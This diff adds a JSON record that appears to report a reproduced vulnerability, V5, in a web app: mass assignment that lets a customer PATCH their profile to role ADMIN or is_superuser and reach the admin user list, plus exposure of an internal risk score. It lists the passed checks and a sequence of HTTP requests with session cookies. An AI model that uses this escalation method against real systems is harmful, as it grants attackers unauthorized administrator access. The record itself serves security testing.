@@ -1,0 +1,117 @@
+{
+  "id": "V5",
+  "title": "Mass assignment on profile update and excessive data exposure",
+  "reproduced": true,
+  "summary": "The profile serializer writes every submitted field (role and is_superuser included), and the transaction serializer exposes the internal risk score to the customer.",
+  "checks": [
+    {
+      "check": "customer escalates their own role to ADMIN",
+      "passed": true,
+      "evidence": "role now ADMIN"
+    },
+    {
+      "check": "customer sets is_superuser and reaches the administrator user list",
+      "passed": true,
+      "evidence": "status 200"
+    },
+    {
+      "check": "transaction payload includes the internal risk_score field",
+      "passed": true,
+      "evidence": "65 rows returned"
+    }
+  ],
+  "exchanges": [
+    {
+      "step": "01-register-pocr999950",
+      "request": "POST /api/auth/register",
+      "status": 201,
+      "location": "",
+      "set_cookie": ""
+    },
+    {
+      "step": "02-get-login-page-pocr999950",
+      "request": "GET /login/",
+      "status": 200,
+      "location": "",
+      "set_cookie": "csrftoken=cdMOjAj00fzKeEayKg3kNruzTXY76ulm; expires=Fri, 03 Dec 2027 18:20:36 GMT; Max-Age=31449600; Path=/; SameSite=Lax"
+    },
+    {
+      "step": "03-new-customer-login",
+      "request": "POST /login/",
+      "status": 302,
+      "location": "/dashboard/",
+      "set_cookie": "sessionid=sz93765sm42lysmmj24uw966ahldazc7; expires=Fri, 18 Dec 2026 18:20:37 GMT; HttpOnly; Max-Age=1209600; Path=/; SameSite=Lax"
+    },
+    {
+      "step": "04-patch-profile-role-ADMIN",
+      "request": "PATCH /api/profile",
+      "status": 200,
+      "location": "",
+      "set_cookie": ""
+    },
+    {
+      "step": "05-me-after-role-patch",
+      "request": "GET /api/auth/me",
+      "status": 200,
+      "location": "",
+      "set_cookie": ""
+    },
+    {
+      "step": "06-register-pocs5ce028",
+      "request": "POST /api/auth/register",
+      "status": 201,
+      "location": "",
+      "set_cookie": ""
+    },
+    {
+      "step": "07-get-login-page-pocs5ce028",
+      "request": "GET /login/",
+      "status": 200,
+      "location": "",
+      "set_cookie": "csrftoken=LvlLAPI0FS3kieLmGawHPZo7nCgdavdI; expires=Fri, 03 Dec 2027 18:20:38 GMT; Max-Age=31449600; Path=/; SameSite=Lax"
+    },
+    {
+      "step": "08-second-customer-login",
+      "request": "POST /login/",
+      "status": 302,
+      "location": "/dashboard/",
+      "set_cookie": "sessionid=r41gonxzdiv95oq2lwe7za1f8rnzbc8d; expires=Fri, 18 Dec 2026 18:20:38 GMT; HttpOnly; Max-Age=1209600; Path=/; SameSite=Lax"
+    },
+    {
+      "step": "09-patch-profile-is_superuser",
+      "request": "PATCH /api/profile",
+      "status": 200,
+      "location": "",
+      "set_cookie": ""
+    },
+    {
+      "step": "10-superuser-flag-reaches-admin-api",
+      "request": "GET /api/admin/users",
+      "status": 200,
+      "location": "",
+      "set_cookie": ""
+    },
+    {
+      "step": "11-get-login-page-shazil",
+      "request": "GET /login/",
+      "status": 200,
+      "location": "",
+      "set_cookie": "csrftoken=pDoCZ25Si4OZhVEaAwFxybODRpuG9bhu; expires=Fri, 03 Dec 2027 18:20:38 GMT; Max-Age=31449600; Path=/; SameSite=Lax"
+    },
+    {
+      "step": "12-shazil-login",
+      "request": "POST /login/",
+      "status": 302,
+      "location": "/dashboard/",
+      "set_cookie": "sessionid=tmer1kfpbrhspawgs4swgup87ub9b1md; expires=Fri, 18 Dec 2026 18:20:39 GMT; HttpOnly; Max-Age=1209600; Path=/; SameSite=Lax"
+    },
+    {
+      "step": "13-shazil-lists-transactions",
+      "request": "GET /api/transactions",
+      "status": 200,
+      "location": "",
+      "set_cookie": ""
+    }
+  ],
+  "generated_at": "2026-12-04T18:20:39+00:00"
+}
